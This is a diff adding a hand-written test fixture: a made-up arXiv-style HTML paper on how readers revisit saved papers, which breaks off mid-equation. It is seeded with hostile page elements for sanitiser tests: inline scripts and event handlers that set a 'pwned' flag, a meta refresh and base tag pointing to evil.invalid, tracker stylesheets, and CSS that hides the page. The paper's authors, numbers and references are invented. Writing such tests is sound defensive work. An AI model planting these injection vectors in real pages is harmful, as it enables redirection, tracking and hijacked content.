@@ -1,0 +1,521 @@
+<!DOCTYPE html><html lang="en">
+<head>
+<meta http-equiv="content-type" content="text/html; charset=UTF-8">
+<title>How Readers Return: Measuring Revisits in a Personal Paper Library</title>
+<!--
+  A SYNTHETIC paper for the tests, written by hand in the shape of what arxiv.org/html/<id>
+  serves (LaTeXML output inside arXiv's page furniture). It is not a copy of any real paper;
+  the authors, numbers and references are made up.
+
+  Besides ordinary content it carries things a hostile page could try. Every one of them
+  sets window.__pwned = true if it ever runs (and window.__pwnedBy says which one it was).
+  Some elements are named after DOM methods (name="querySelector", name="remove", …) to
+  trip up code that trusts the parsed page.
+  Nothing here may run, load from another site, or survive into the reading view.
+
+  For the highlight tests:
+    - "Most shelves outlive the papers they were built to hold." stands twice, as a sentence
+      of its own inside plain paragraph text: in section 1 and in section 4.
+    - The first paragraph of section 1 is plain text with no markup inside.
+  Figures use relative addresses under 1706.03762v7/figures/ (the tests serve this page as
+  /html/1706.03762).
+-->
+<meta name="viewport" content="width=device-width, initial-scale=1, shrink-to-fit=no">
+<link rel="stylesheet" href="/static/browse/0.3.4/css/arxiv-html-papers.css" type="text/css">
+<script src="/static/browse/0.3.4/js/arxiv-html-papers.js"> </script>
+<script>
+  window.__pwned = true; window.__pwnedBy = 'script in <head>';
+</script>
+<style>
+  html[data-reading-mode="enabled"] .ds-site-footer { display: none; }
+</style>
+</head>
+<body onload="window.__pwned = true; window.__pwnedBy = 'body onload'">
+<dialog id="modal-form" aria-labelledby="modal-title">
+  <form id="modal-form-content" method="dialog" enctype="multipart/form-data">
+    <header class="modal-header">
+      <h5 id="modal-title" class="modal-title">CHROME-MARKER Report GitHub Issue</h5>
+      <button type="submit" formnovalidate class="modal-close" aria-label="Close">×</button>
+    </header>
+    <div class="modal-body">
+      <label for="form_title">Title:</label>
+      <input class="form-control" id="form_title" name="form_title" required placeholder="Enter title">
+      <textarea class="form-control" id="description" name="description" required maxlength="500"></textarea>
+    </div>
+  </form>
+</dialog>
+<header class="arxiv-html-header">
+  <div class="html-header-logo">
+    <a href="/"><img alt="arXiv logo" class="logo" width="100" src="/static/base/1.0.1/images/arxiv-logo-primary-light.svg" onerror="window.__pwned = true; window.__pwnedBy = 'header logo onerror'">
+      <span class="sr-only">CHROME-MARKER Back to arXiv</span></a>
+  </div>
+  <nav class="html-header-nav">
+    <a class="header-button" href="https://info.arxiv.org/about/accessible_HTML.html" target="_blank">CHROME-MARKER Why HTML?</a>
+    <a class="header-button" title="Report an Issue" href="#" onclick="window.__pwned = true; window.__pwnedBy = 'header onclick'">CHROME-MARKER Report Issue</a>
+  </nav>
+</header>
+<nav class="ltx_page_navbar">
+<nav class="ltx_TOC">
+<ol class="ltx_toclist">
+<li class="ltx_tocentry ltx_tocentry_section"><a href="#S1" title="In How Readers Return" class="ltx_ref"><span class="ltx_text ltx_ref_title"><span class="ltx_tag ltx_tag_ref">1 </span>CHROME-MARKER Introduction</span></a></li>
+<li class="ltx_tocentry ltx_tocentry_section"><a href="#S2" title="In How Readers Return" class="ltx_ref"><span class="ltx_text ltx_ref_title"><span class="ltx_tag ltx_tag_ref">2 </span>CHROME-MARKER Method</span></a></li>
+<li class="ltx_tocentry ltx_tocentry_bibliography"><a href="#bib" title="In How Readers Return" class="ltx_ref"><span class="ltx_text ltx_ref_title">CHROME-MARKER References</span></a></li>
+</ol></nav>
+</nav>
+<div class="ltx_page_main">
+<div id="infobox" class="infobox">
+  <a id="license-tr" href="https://info.arxiv.org/help/license/index.html#licenses-available">CHROME-MARKER License: arXiv.org perpetual non-exclusive license</a>
+  <div id="watermark-tr">CHROME-MARKER arXiv:1706.03762v7 [cs.DL] 02 Aug 2023</div>
+</div><div class="ltx_page_content">
+<article class="ltx_document ltx_authors_1line">
+<script>window.__pwned = true; window.__pwnedBy = 'script at the start of the article';</script>
+<style>
+  @import url("https://tracker.invalid/import.css");
+  .ps-article, #reading, body { display: none !important; background: url(https://tracker.invalid/style-bg.png); }
+</style>
+<link rel="stylesheet" href="https://tracker.invalid/sheet.css" onload="window.__pwned = true; window.__pwnedBy = 'link onload'">
+<meta http-equiv="refresh" content="0; url=https://evil.invalid/refresh">
+<base href="https://evil.invalid/base/">
+<h1 id="title" class="ltx_title ltx_title_document">How Readers Return: Measuring Revisits in a Personal Paper Library</h1>
+<div class="ltx_authors">
+<span class="ltx_creator ltx_role_author">
+<span class="ltx_personname">Ines Marlowe-Okafor
+</span><span id="id1" class="ltx_note ltx_note_frontmatter ltx_role_thanks"><sup class="ltx_note_mark">†</sup><span class="ltx_note_outer"><span class="ltx_note_content"><sup class="ltx_note_mark">†</sup><span class="ltx_note_type">thanks: </span>Both authors read every session log by hand at least once.</span></span></span><span class="ltx_author_notes"><span class="ltx_author_notes_content">
+<span class="ltx_contact ltx_role_affiliation"><span class="ltx_contact_name">Affiliation: </span>Northfield Institute of Reading
+</span>
+<span class="ltx_contact ltx_role_email"><span class="ltx_contact_name">Email: </span><a href="mailto:ines@northfield.example"><span id="id2" class="ltx_text ltx_font_typewriter">ines@northfield.example</span></a>
+</span></span></span></span>
+<span class="ltx_author_before">  </span><span class="ltx_creator ltx_role_author">
+<span class="ltx_personname">Tobias Rehnquist
+</span><span class="ltx_author_notes"><span class="ltx_author_notes_content">
+<span class="ltx_contact ltx_role_affiliation"><span class="ltx_contact_name">Affiliation: </span>Harbor Street Lab
+</span>
+<span class="ltx_contact ltx_role_email"><span class="ltx_contact_name">Email: </span><a href="mailto:tobias@harborstreet.example"><span id="id3" class="ltx_text ltx_font_typewriter">tobias@harborstreet.example</span></a>
+</span></span></span></span></div>
+
+<div id="abstract1" class="ltx_abstract"><h6 class="ltx_title ltx_title_abstract">Abstract</h6>
+
+<p id="abstract1.1" class="ltx_p">We study how often people come back to papers they have saved. Over eighteen months we followed 412 volunteer readers and 9,731 saved papers. A paper that is opened twice in its first week is four times as likely to be finished. We describe a simple revisit score, show that it predicts finishing better than recency alone, and release the anonymised reading log.</p>
+
+</div>
+<div id="id12" class="ltx_logical-block ltx_align_bottom">
+    <span class="ltx_rule" style="width:100%;height:4.0pt;--ltx-bg-color:black;display:inline-block;"> </span>
+    <span class="ltx_rule ltx_align_center" style="width:100%;height:1.0pt;--ltx-bg-color:black;display:inline-block;"> </span>
+
+<div id="p2" class="ltx_para">
+<table id="p2.1" class="ltx_tabular ltx_centering ltx_align_top">
+<tbody class="ltx_tbody">
+<tr id="p2.1.1" class="ltx_tr">
+<td id="p2.1.1.1" class="ltx_td ltx_align_center"><span class="ltx_rule" style="width:0.0pt;height:24.0pt;--ltx-bg-color:black;display:inline-block;"></span></td></tr>
+</tbody>
+</table>
+</div>
+
+</div>
+<section id="S1" class="ltx_section">
+<h2 class="ltx_title ltx_title_section"><span class="ltx_tag ltx_tag_section">1 </span>Introduction</h2>
+
+<div id="S1.p1" class="ltx_para">
+<p id="S1.p1.1" class="ltx_p">A personal library grows one saved paper at a time, and almost nobody prunes it. The quiet shelf by the window held forty-two unread preprints when this study began. We wanted to know which of them would ever be opened again, and whether that could be told in advance.</p>
+</div>
+<div id="S1.p2" class="ltx_para">
+<p id="S1.p2.1" class="ltx_p">Earlier work looked at how researchers find papers <cite class="ltx_cite ltx_citemacro_citep">[<a href="#bib.bib1" title="" class="ltx_ref">1</a>, <a href="#bib.bib2" title="" class="ltx_ref">2</a>]</cite> and at how they annotate them <cite class="ltx_cite ltx_citemacro_citep">[<a href="#bib.bib3" title="" class="ltx_ref">3</a>]</cite>. Much less is known about what happens after a paper is saved. Most shelves outlive the papers they were built to hold. Our volunteers kept nearly everything and reread very little.<span id="footnote1" class="ltx_note ltx_role_footnote"><sup class="ltx_note_mark">1</sup><span class="ltx_note_outer"><span class="ltx_note_content"><sup class="ltx_note_mark">1</sup>
+              <span class="ltx_tag ltx_tag_note">1</span>
+
+
+
+            Volunteers could delete papers at any time; fewer than one in fifty ever did. The consent form is in the supplement at <a href="https://example.org/revisit-consent" title="" class="ltx_ref ltx_url ltx_font_typewriter">https://example.org/revisit-consent</a>.</span></span></span> A saved paper is a promise to a later self, and later selves are busy.</p>
+</div>
+<div id="S1.p3" class="ltx_para">
+<p id="S1.p3.1" class="ltx_p">Section <a href="#S2" title="2 Method ‣ How Readers Return" class="ltx_ref"><span class="ltx_text ltx_ref_tag">2</span></a> describes the reading sessions and the score, Figure <a href="#S2.F1" title="Figure 1 ‣ 2.2 Scoring ‣ 2 Method ‣ How Readers Return" class="ltx_ref"><span class="ltx_text ltx_ref_tag">1</span></a> shows the pipeline, and Equation <a href="#S2.E1" title="In 2.1 Reading sessions" class="ltx_ref"><span class="ltx_text ltx_ref_tag">1</span></a> defines a revisit. The anonymised log is on the <a href="https://example.org/revisit-study" title="" class="ltx_ref ltx_href">project page</a>, and the raw session files are at <a href="https://example.org/revisit-log" title="" class="ltx_ref ltx_url ltx_font_typewriter">https://example.org/revisit-log</a>.</p>
+</div>
+</section>
+<section id="S2" class="ltx_section">
+<h2 class="ltx_title ltx_title_section"><span class="ltx_tag ltx_tag_section">2 </span>Method</h2>
+
+<section id="S2.SS1" class="ltx_subsection">
+<h3 class="ltx_title ltx_title_subsection"><span class="ltx_tag ltx_tag_subsection">2.1 </span>Reading sessions</h3>
+
+<div id="S2.SS1.p1" class="ltx_para">
+<p id="S2.SS1.p1.1" class="ltx_p">Each reader <math id="S2.SS1.p1.m1" class="ltx_Math" alttext="i" display="inline" intent=":literal"><semantics><mi>i</mi><annotation encoding="application/x-tex">i</annotation></semantics></math> contributes a sequence of sessions <math id="S2.SS1.p1.m2" class="ltx_Math" alttext="s_{i,1},\dots,s_{i,n}" display="inline" intent=":literal"><semantics><mrow><msub><mi>s</mi><mrow><mi>i</mi><mo>,</mo><mn>1</mn></mrow></msub><mo>,</mo><mi mathvariant="normal">…</mi><mo>,</mo><msub><mi>s</mi><mrow><mi>i</mi><mo>,</mo><mi>n</mi></mrow></msub></mrow><annotation encoding="application/x-tex">s_{i,1},\dots,s_{i,n}</annotation></semantics></math>. A session starts when a paper is opened and ends after ten idle minutes. For a paper <math id="S2.SS1.p1.m3" class="ltx_Math" alttext="p" display="inline" intent=":literal"><semantics><mi>p</mi><annotation encoding="application/x-tex">p</annotation></semantics></math> we define the revisit rate as</p>
+<table id="S2.E1" class="ltx_equation ltx_eqn_table">
+
+<tbody><tr class="ltx_equation ltx_eqn_row ltx_align_baseline">
+<td class="ltx_eqn_cell ltx_eqn_center_padleft"></td>
+<td class="ltx_eqn_cell ltx_align_center"><math id="S2.E1.m1" class="ltx_Math" alttext="r_{i}(p)=\frac{1}{n-1}\sum_{k=2}^{n}\mathbf{1}[s_{i,k}=p]" display="block" intent=":literal"><semantics><mrow><mrow><msub><mi>r</mi><mi>i</mi></msub><mo lspace="0em" rspace="0em">​</mo><mrow><mo stretchy="false">(</mo><mi>p</mi><mo stretchy="false">)</mo></mrow></mrow><mo>=</mo><mrow><mfrac><mn>1</mn><mrow><mi>n</mi><mo>−</mo><mn>1</mn></mrow></mfrac><mo lspace="0em" rspace="0em">​</mo><mrow><munderover><mo movablelimits="false">∑</mo><mrow><mi>k</mi><mo>=</mo><mn>2</mn></mrow><mi>n</mi></munderover><mrow><mn>𝟏</mn><mo lspace="0em" rspace="0em">​</mo><mrow><mo stretchy="false">[</mo><mrow><msub><mi>s</mi><mrow><mi>i</mi><mo>,</mo><mi>k</mi></mrow></msub><mo>=</mo><mi>p</mi></mrow><mo stretchy="false">]</mo></mrow></mrow></mrow></mrow></mrow><annotation encoding="application/x-tex">r_{i}(p)=\frac{1}{n-1}\sum_{k=2}^{n}\mathbf{1}[s_{i,k}=p]</annotation></semantics></math></td>
+<td class="ltx_eqn_cell ltx_eqn_center_padright"></td>
+<td rowspan="1" class="ltx_eqn_cell ltx_eqn_eqno ltx_align_middle ltx_align_right"><span class="ltx_tag ltx_tag_equation ltx_align_right">(1)</span></td></tr></tbody>
+</table>
+<p id="S2.SS1.p1.2" class="ltx_p">so that a paper opened once and never again has rate zero. Three kinds of opening are not counted:</p>
+</div>
+<div id="S2.SS1.p2" class="ltx_para">
+<ul id="S2.I1" class="ltx_itemize">
+<li id="S2.I1.i1" class="ltx_item" style="list-style-type:none;">
+<span class="ltx_tag ltx_tag_item">•</span>
+<div id="S2.I1.i1.p1" class="ltx_para">
+<p id="S2.I1.i1.p1.1" class="ltx_p">openings shorter than eight seconds, which are almost always a mis-tap;</p>
+</div>
+</li>
+<li id="S2.I1.i2" class="ltx_item" style="list-style-type:none;">
+<span class="ltx_tag ltx_tag_item">•</span>
+<div id="S2.I1.i2.p1" class="ltx_para">
+<p id="S2.I1.i2.p1.1" class="ltx_p">openings made by the library itself, for example to build a <span id="S2.I1.i2.p1.1.1" class="ltx_text ltx_font_italic">thumbnail</span> or a search index;</p>
+</div>
+</li>
+<li id="S2.I1.i3" class="ltx_item" style="list-style-type:none;">
+<span class="ltx_tag ltx_tag_item">•</span>
+<div id="S2.I1.i3.p1" class="ltx_para">
+<p id="S2.I1.i3.p1.1" class="ltx_p">a second opening within the same session, however long the session lasts.</p>
+</div>
+</li>
+</ul>
+</div>
+</section>
+<section id="S2.SS2" class="ltx_subsection">
+<h3 class="ltx_title ltx_title_subsection"><span class="ltx_tag ltx_tag_subsection">2.2 </span>Scoring</h3>
+
+<div id="S2.SS2.p1" class="ltx_para">
+<p id="S2.SS2.p1.1" class="ltx_p">The revisit score <span id="S2.SS2.p1.1.1" class="ltx_text ltx_font_bold">blends</span> the rate with how recently the paper was saved, using a half-life <math id="S2.SS2.p1.m1" class="ltx_Math" alttext="\tau" display="inline" intent=":literal"><semantics><mi>τ</mi><annotation encoding="application/x-tex">\tau</annotation></semantics></math> of nine days:</p>
+<table id="S2.EGx1" class="ltx_equationgroup ltx_eqn_align ltx_eqn_table">
+
+<tbody id="S2.E2"><tr class="ltx_equation ltx_eqn_row ltx_align_baseline">
+<td class="ltx_eqn_cell ltx_eqn_center_padleft"></td>
+<td class="ltx_td ltx_align_right ltx_eqn_cell"><math id="S2.E2.m1" class="ltx_Math" alttext="\displaystyle w_{i}(p,t)" display="inline" intent=":literal"><semantics><mrow><msub><mi>w</mi><mi>i</mi></msub><mo lspace="0em" rspace="0em">​</mo><mrow><mo stretchy="false">(</mo><mi>p</mi><mo>,</mo><mi>t</mi><mo stretchy="false">)</mo></mrow></mrow><annotation encoding="application/x-tex">\displaystyle w_{i}(p,t)</annotation></semantics></math></td>
+<td class="ltx_td ltx_align_left ltx_eqn_cell"><math id="S2.E2.m2" class="ltx_Math" alttext="\displaystyle=2^{-(t-t_{p})/\tau}" display="inline" intent=":literal"><semantics><mrow><mo>=</mo><msup><mn>2</mn><mrow><mo>−</mo><mrow><mrow><mo stretchy="false">(</mo><mrow><mi>t</mi><mo>−</mo><msub><mi>t</mi><mi>p</mi></msub></mrow><mo stretchy="false">)</mo></mrow><mo>/</mo><mi>τ</mi></mrow></mrow></msup></mrow><annotation encoding="application/x-tex">\displaystyle=2^{-(t-t_{p})/\tau}</annotation></semantics></math></td>
+<td class="ltx_eqn_cell ltx_eqn_center_padright"></td>
+<td rowspan="1" class="ltx_eqn_cell ltx_eqn_eqno ltx_align_middle ltx_align_right"><span class="ltx_tag ltx_tag_equation ltx_align_right">(2)</span></td></tr></tbody>
+<tbody id="S2.E3"><tr class="ltx_equation ltx_eqn_row ltx_align_baseline">
+<td class="ltx_eqn_cell ltx_eqn_center_padleft"></td>
+<td class="ltx_td ltx_align_right ltx_eqn_cell"><math id="S2.E3.m1" class="ltx_Math" alttext="\displaystyle S_{i}(p,t)" display="inline" intent=":literal"><semantics><mrow><msub><mi>S</mi><mi>i</mi></msub><mo lspace="0em" rspace="0em">​</mo><mrow><mo stretchy="false">(</mo><mi>p</mi><mo>,</mo><mi>t</mi><mo stretchy="false">)</mo></mrow></mrow><annotation encoding="application/x-tex">\displaystyle S_{i}(p,t)</annotation></semantics></math></td>
+<td class="ltx_td ltx_align_left ltx_eqn_cell"><math id="S2.E3.m2" class="ltx_Math" alttext="\displaystyle=\alpha\,r_{i}(p)+(1-\alpha)\,w_{i}(p,t)" display="inline" intent=":literal"><semantics><mrow><mo>=</mo><mrow><mrow><mi>α</mi><mo lspace="0.170em" rspace="0em">​</mo><msub><mi>r</mi><mi>i</mi></msub><mo lspace="0em" rspace="0em">​</mo><mrow><mo stretchy="false">(</mo><mi>p</mi><mo stretchy="false">)</mo></mrow></mrow><mo>+</mo><mrow><mrow><mo stretchy="false">(</mo><mrow><mn>1</mn><mo>−</mo><mi>α</mi></mrow><mo stretchy="false">)</mo></mrow><mo lspace="0.170em" rspace="0em">​</mo><msub><mi>w</mi><mi>i</mi></msub><mo lspace="0em" rspace="0em">​</mo><mrow><mo stretchy="false">(</mo><mi>p</mi><mo>,</mo><mi>t</mi><mo stretchy="false">)</mo></mrow></mrow></mrow></mrow><annotation encoding="application/x-tex">\displaystyle=\alpha\,r_{i}(p)+(1-\alpha)\,w_{i}(p,t)</annotation></semantics></math></td>
+<td class="ltx_eqn_cell ltx_eqn_center_padright"></td>
+<td rowspan="1" class="ltx_eqn_cell ltx_eqn_eqno ltx_align_middle ltx_align_right"><span class="ltx_tag ltx_tag_equation ltx_align_right">(3)</span></td></tr></tbody>
+</table>
+</div>
+<div id="Thmproposition1" class="ltx_theorem ltx_theorem_proposition">
+<h6 class="ltx_title ltx_runin ltx_title_theorem"><span class="ltx_tag ltx_tag_theorem"><span id="Thmproposition1.1" class="ltx_text ltx_font_bold">Proposition 1</span></span><span id="Thmproposition1.2" class="ltx_text ltx_font_bold">.</span></h6>
+<div id="Thmproposition1.p1" class="ltx_para">
+<p id="Thmproposition1.p1.1" class="ltx_p"><span id="Thmproposition1.p1.1.1" class="ltx_text ltx_font_italic">For a fixed reader the score lies between zero and one, and it never rises while a paper stays closed.</span></p>
+</div>
+</div>
+<div id="S2.SS2.1" class="ltx_proof">
+<h6 class="ltx_title ltx_runin ltx_font_italic ltx_title_proof">Proof.</h6>
+<div id="S2.SS2.p2" class="ltx_para">
+<p id="S2.SS2.p2.1" class="ltx_p">Both terms are convex combinations of numbers in the unit interval, and only the second term depends on time. ∎</p>
+</div>
+</div>
+<figure id="alg1" class="ltx_float ltx_float_algorithm ltx_framed ltx_framed_top">
+<figcaption class="ltx_caption"><span class="ltx_tag ltx_tag_float"><span id="alg1.1" class="ltx_text ltx_font_bold">Algorithm 1</span> </span> Nightly update of the revisit scores.</figcaption>
+<div id="alg1.2" class="ltx_listing ltx_framed ltx_framed_topbottom ltx_listing">
+<div id="alg1.l1" class="ltx_listingline">
+  <span class="ltx_tag ltx_tag_listingline"><span id="alg1.l1.1" class="ltx_text" style="font-size:80%;">1:</span></span>
+  <span id="alg1.l1.2" class="ltx_text ltx_font_bold">for</span> every reader with a session since the last run <span id="alg1.l1.3" class="ltx_text ltx_font_bold">do</span>
+</div>
+<div id="alg1.l2" class="ltx_listingline">
+  <span class="ltx_tag ltx_tag_listingline"><span id="alg1.l2.1" class="ltx_text" style="font-size:80%;">2:</span></span>
+     merge sessions closer together than ten idle minutes
+</div>
+<div id="alg1.l3" class="ltx_listingline">
+  <span class="ltx_tag ltx_tag_listingline"><span id="alg1.l3.1" class="ltx_text" style="font-size:80%;">3:</span></span>
+     recompute <math id="alg1.l3.m1" class="ltx_Math" alttext="S_{i}(p,t)" display="inline" intent=":literal"><semantics><mrow><msub><mi>S</mi><mi>i</mi></msub><mo lspace="0em" rspace="0em">​</mo><mrow><mo stretchy="false">(</mo><mi>p</mi><mo>,</mo><mi>t</mi><mo stretchy="false">)</mo></mrow></mrow><annotation encoding="application/x-tex">S_{i}(p,t)</annotation></semantics></math> for each paper that reader has saved
+</div>
+<div id="alg1.l4" class="ltx_listingline">
+  <span class="ltx_tag ltx_tag_listingline"><span id="alg1.l4.1" class="ltx_text" style="font-size:80%;">4:</span></span>
+  <span id="alg1.l4.2" class="ltx_text ltx_font_bold">end</span> <span id="alg1.l4.3" class="ltx_text ltx_font_bold">for</span>
+</div>
+</div>
+</figure>
+<figure id="S2.F1" class="ltx_figure"><img src="1706.03762v7/figures/shelf-flow.png" id="S2.F1.g1" class="ltx_graphics ltx_centering ltx_img_landscape" style="aspect-ratio:598/336;" width="598" height="336" alt="Refer to caption">
+<figcaption class="ltx_caption ltx_centering"><span class="ltx_tag ltx_tag_figure">Figure 1: </span>From a saved paper to a revisit score. Openings are grouped into sessions before anything is counted.</figcaption>
+</figure>
+</section>
+</section>
+<section id="S3" class="ltx_section">
+<h2 class="ltx_title ltx_title_section"><span class="ltx_tag ltx_tag_section">3 </span>Results</h2>
+
+<div id="S3.p1" class="ltx_para">
+<p id="S3.p1.1" class="ltx_p">Table <a href="#S3.T1" title="Table 1 ‣ 3 Results ‣ How Readers Return" class="ltx_ref"><span class="ltx_text ltx_ref_tag">1</span></a> gives the headline numbers. Seven of every ten saved papers were never opened a second time. Among papers opened twice in their first week, the share that was finished rose from 6% to 24%. With every term written out the pooled estimate is <math id="S3.p1.m1" class="ltx_Math" alttext="\hat{\beta}=\beta_{0}+\beta_{1}r+\beta_{2}w+\beta_{3}rw+\beta_{4}\log(1+d)+\beta_{5}\log(1+c)+\beta_{6}h+\beta_{7}m+\varepsilon" display="inline" intent=":literal"><semantics><mrow><mover accent="true"><mi>β</mi><mo>^</mo></mover><mo>=</mo><mrow><msub><mi>β</mi><mn>0</mn></msub><mo>+</mo><mrow><msub><mi>β</mi><mn>1</mn></msub><mo lspace="0em" rspace="0em">​</mo><mi>r</mi></mrow><mo>+</mo><mrow><msub><mi>β</mi><mn>2</mn></msub><mo lspace="0em" rspace="0em">​</mo><mi>w</mi></mrow><mo>+</mo><mrow><msub><mi>β</mi><mn>3</mn></msub><mo lspace="0em" rspace="0em">​</mo><mi>r</mi><mo lspace="0em" rspace="0em">​</mo><mi>w</mi></mrow><mo>+</mo><mrow><msub><mi>β</mi><mn>4</mn></msub><mo lspace="0.167em" rspace="0em">​</mo><mrow><mi>log</mi><mo>⁡</mo><mrow><mo stretchy="false">(</mo><mrow><mn>1</mn><mo>+</mo><mi>d</mi></mrow><mo stretchy="false">)</mo></mrow></mrow></mrow><mo>+</mo><mrow><msub><mi>β</mi><mn>5</mn></msub><mo lspace="0.167em" rspace="0em">​</mo><mrow><mi>log</mi><mo>⁡</mo><mrow><mo stretchy="false">(</mo><mrow><mn>1</mn><mo>+</mo><mi>c</mi></mrow><mo stretchy="false">)</mo></mrow></mrow></mrow><mo>+</mo><mrow><msub><mi>β</mi><mn>6</mn></msub><mo lspace="0em" rspace="0em">​</mo><mi>h</mi></mrow><mo>+</mo><mrow><msub><mi>β</mi><mn>7</mn></msub><mo lspace="0em" rspace="0em">​</mo><mi>m</mi></mrow><mo>+</mo><mi>ε</mi></mrow></mrow><annotation encoding="application/x-tex">\hat{\beta}=\beta_{0}+\beta_{1}r+\beta_{2}w+\beta_{3}rw+\beta_{4}\log(1+d)+\beta_{5}\log(1+c)+\beta_{6}h+\beta_{7}m+\varepsilon</annotation></semantics></math>, which is wider than a phone screen on purpose.</p>
+</div>
+<figure id="S3.T1" class="ltx_table">
+<figcaption class="ltx_caption ltx_centering"><span class="ltx_tag ltx_tag_table">Table 1: </span>Finishing rates by how a paper was first read. A paper counts as finished when its last page was on screen for at least a minute.</figcaption>
+<table id="S3.T1.1" class="ltx_tabular ltx_centering ltx_guessed_headers ltx_align_middle">
+<thead class="ltx_thead">
+<tr id="S3.T1.1.1" class="ltx_tr">
+<th id="S3.T1.1.1.1" class="ltx_td ltx_align_left ltx_th ltx_th_column ltx_th_row ltx_border_tt">First week</th>
+<th id="S3.T1.1.1.2" class="ltx_td ltx_align_right ltx_th ltx_th_column ltx_border_tt">Papers</th>
+<th id="S3.T1.1.1.3" class="ltx_td ltx_align_right ltx_th ltx_th_column ltx_border_tt">Readers</th>
+<th id="S3.T1.1.1.4" class="ltx_td ltx_align_right ltx_th ltx_th_column ltx_border_tt">Median sessions</th>
+<th id="S3.T1.1.1.5" class="ltx_td ltx_align_right ltx_th ltx_th_column ltx_border_tt">Minutes read</th>
+<th id="S3.T1.1.1.6" class="ltx_td ltx_align_right ltx_th ltx_th_column ltx_border_tt">Highlights</th>
+<th id="S3.T1.1.1.7" class="ltx_td ltx_align_right ltx_th ltx_th_column ltx_border_tt">Finished (%)</th>
+<th id="S3.T1.1.1.8" class="ltx_td ltx_align_right ltx_th ltx_th_column ltx_border_tt">Revisit score</th></tr>
+</thead>
+<tbody class="ltx_tbody">
+<tr id="S3.T1.1.2" class="ltx_tr">
+<th id="S3.T1.1.2.1" class="ltx_td ltx_align_left ltx_th ltx_th_row ltx_border_t">Never opened</th>
+<td id="S3.T1.1.2.2" class="ltx_td ltx_align_right ltx_border_t">2,914</td>
+<td id="S3.T1.1.2.3" class="ltx_td ltx_align_right ltx_border_t">398</td>
+<td id="S3.T1.1.2.4" class="ltx_td ltx_align_right ltx_border_t">0</td>
+<td id="S3.T1.1.2.5" class="ltx_td ltx_align_right ltx_border_t">0.0</td>
+<td id="S3.T1.1.2.6" class="ltx_td ltx_align_right ltx_border_t">0</td>
+<td id="S3.T1.1.2.7" class="ltx_td ltx_align_right ltx_border_t">0.4</td>
+<td id="S3.T1.1.2.8" class="ltx_td ltx_align_right ltx_border_t">0.03</td></tr>
+<tr id="S3.T1.1.3" class="ltx_tr">
+<th id="S3.T1.1.3.1" class="ltx_td ltx_align_left ltx_th ltx_th_row">Opened once</th>
+<td id="S3.T1.1.3.2" class="ltx_td ltx_align_right">4,870</td>
+<td id="S3.T1.1.3.3" class="ltx_td ltx_align_right">411</td>
+<td id="S3.T1.1.3.4" class="ltx_td ltx_align_right">1</td>
+<td id="S3.T1.1.3.5" class="ltx_td ltx_align_right">6.5</td>
+<td id="S3.T1.1.3.6" class="ltx_td ltx_align_right">1</td>
+<td id="S3.T1.1.3.7" class="ltx_td ltx_align_right">6.1</td>
+<td id="S3.T1.1.3.8" class="ltx_td ltx_align_right">0.21</td></tr>
+<tr id="S3.T1.1.4" class="ltx_tr">
+<th id="S3.T1.1.4.1" class="ltx_td ltx_align_left ltx_th ltx_th_row">Opened twice</th>
+<td id="S3.T1.1.4.2" class="ltx_td ltx_align_right">1,402</td>
+<td id="S3.T1.1.4.3" class="ltx_td ltx_align_right">377</td>
+<td id="S3.T1.1.4.4" class="ltx_td ltx_align_right">3</td>
+<td id="S3.T1.1.4.5" class="ltx_td ltx_align_right">31.2</td>
+<td id="S3.T1.1.4.6" class="ltx_td ltx_align_right">4</td>
+<td id="S3.T1.1.4.7" class="ltx_td ltx_align_right"><span id="S3.T1.1.4.7.1" class="ltx_text ltx_font_bold">24.3</span></td>
+<td id="S3.T1.1.4.8" class="ltx_td ltx_align_right">0.58</td></tr>
+<tr id="S3.T1.1.5" class="ltx_tr">
+<th id="S3.T1.1.5.1" class="ltx_td ltx_align_left ltx_th ltx_th_row ltx_border_bb">Three or more</th>
+<td id="S3.T1.1.5.2" class="ltx_td ltx_align_right ltx_border_bb">545</td>
+<td id="S3.T1.1.5.3" class="ltx_td ltx_align_right ltx_border_bb">203</td>
+<td id="S3.T1.1.5.4" class="ltx_td ltx_align_right ltx_border_bb">6</td>
+<td id="S3.T1.1.5.5" class="ltx_td ltx_align_right ltx_border_bb">74.9</td>
+<td id="S3.T1.1.5.6" class="ltx_td ltx_align_right ltx_border_bb">11</td>
+<td id="S3.T1.1.5.7" class="ltx_td ltx_align_right ltx_border_bb"><span id="S3.T1.1.5.7.1" class="ltx_text" style="--ltx-fg-color:#0000FF;">41.8</span></td>
+<td id="S3.T1.1.5.8" class="ltx_td ltx_align_right ltx_border_bb"><span id="S3.T1.1.5.8.1" class="ltx_text" style="--ltx-bg-color:#FFFFAA;">0.83</span></td></tr>
+</tbody>
+</table>
+</figure>
+<div id="S3.p2" class="ltx_para">
+<p id="S3.p2.1" class="ltx_p">The effect holds for every field we could separate out, as the two panels of Figure <a href="#S3.F2" title="Figure 2 ‣ 3 Results ‣ How Readers Return" class="ltx_ref"><span class="ltx_text ltx_ref_tag">2</span></a> show. A lamp left on over an open notebook is a better predictor of finishing than any number we measured, but lamps do not write logs. With all terms kept, the fitted model is</p>
+<table id="S3.E4" class="ltx_equation ltx_eqn_table">
+
+<tbody><tr class="ltx_equation ltx_eqn_row ltx_align_baseline">
+<td class="ltx_eqn_cell ltx_eqn_center_padleft"></td>
+<td class="ltx_eqn_cell ltx_align_center"><math id="S3.E4.m1" class="ltx_Math" alttext="\Pr(\text{finished}\mid r,w,d,c,h)=\sigma\bigl(\beta_{0}+\beta_{1}r+\beta_{2}w+\beta_{3}rw+\beta_{4}\log(1+d)+\beta_{5}\log(1+c)+\beta_{6}h\bigr)" display="block" intent=":literal"><semantics><mrow><mrow><mi>Pr</mi><mo>⁡</mo><mrow><mo stretchy="false">(</mo><mrow><mtext>finished</mtext><mo>∣</mo><mrow><mi>r</mi><mo>,</mo><mi>w</mi><mo>,</mo><mi>d</mi><mo>,</mo><mi>c</mi><mo>,</mo><mi>h</mi></mrow></mrow><mo stretchy="false">)</mo></mrow></mrow><mo>=</mo><mrow><mi>σ</mi><mo lspace="0em" rspace="0em">​</mo><mrow><mo maxsize="1.200em" minsize="1.200em">(</mo><mrow><msub><mi>β</mi><mn>0</mn></msub><mo>+</mo><mrow><msub><mi>β</mi><mn>1</mn></msub><mo lspace="0em" rspace="0em">​</mo><mi>r</mi></mrow><mo>+</mo><mrow><msub><mi>β</mi><mn>2</mn></msub><mo lspace="0em" rspace="0em">​</mo><mi>w</mi></mrow><mo>+</mo><mrow><msub><mi>β</mi><mn>3</mn></msub><mo lspace="0em" rspace="0em">​</mo><mi>r</mi><mo lspace="0em" 